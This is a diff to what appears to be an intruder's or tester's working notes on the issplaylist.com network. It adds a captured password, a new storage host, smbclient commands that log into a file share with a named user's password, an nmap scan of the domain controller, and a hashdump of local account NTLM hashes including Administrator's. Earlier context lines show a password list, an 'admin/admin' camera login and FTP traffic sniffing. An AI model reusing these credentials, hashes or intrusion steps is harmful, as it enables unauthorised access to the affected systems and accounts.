@@ -11,6 +11,7 @@ dr0wSSaP
 tacmot
 Carolina1
 Jasmine1
+D4taD0wnload
 
 http://cam.issplaylist.com - admin/admin
 
@@ -33,6 +34,8 @@ songs.issplaylist.com - 10.142.146.70
 support.issplaylist.com - 10.142.146.50
 
 ops.issplaylist.com - 10.142.145.110
+
+stor.issplaylist.com - 10.142.145.120
 
 
 ***
@@ -372,3 +375,37 @@ find / -name "ftpacctng" 2>/dev/null
 sudo tcpdump -i eth0 'tcp port 21' -vv -A
 
 D4taD0wnload
+
+***
+smbclient -L 10.142.145.120 -U "IP\rlucian"  -m SMB2
+Jasmine1
+
+smbclient -U "IP\rlucian" //stor.issplaylist.com/STOR -m SMB2
+
+Don't forget to set SMBDomain flag
+
+***
+Nmap scan report for dc1.issplaylist.com (10.142.145.150)
+Host is up (0.040s latency).
+Not shown: 988 closed ports
+PORT     STATE SERVICE       VERSION
+53/tcp   open  domain        Microsoft DNS
+88/tcp   open  kerberos-sec  Microsoft Windows Kerberos (server time: 2024-12-12 21:09:48Z)
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: issplaylist.com0., Site: Default-First-Site-Name)
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+593/tcp  open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp  open  tcpwrapped
+3268/tcp open  ldap          Microsoft Windows Active Directory LDAP (Domain: issplaylist.com0., Site: Default-First-Site-Name)
+3269/tcp open  tcpwrapped
+3389/tcp open  ms-wbt-server Microsoft Terminal Services
+Service Info: Host: DC1; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Hashdump from IP stor server
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:9953caea59972ee628e4210e8c0df890:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:58f8e0214224aebc2c5f82fb7cb47ca1:::
+
